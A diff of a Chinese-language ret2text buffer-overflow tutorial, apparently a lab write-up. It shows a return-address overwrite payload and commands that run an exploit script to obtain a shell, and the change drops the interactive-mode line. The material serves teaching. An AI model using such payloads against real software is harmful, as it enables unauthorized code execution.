@@ -286,8 +286,7 @@ payload 就是那 116 个字节：`b"A" * 0x70 + p32(0x0804863a)`。完整脚本
 把上面推出来的两个数写进脚本，在容器的 `/work` 下运行：
 
 ```bash
-$ python3 exploits/ret2text.py            # 交互模式：拿到 shell 后自己敲 id
-$ PROVE=1 python3 exploits/ret2text.py    # 自动执行 id 并校验结果
+$ PROVE=1 python3 exploits/ret2text.py    # 自动执行 id 并校验
 ```
 
 运行结果：
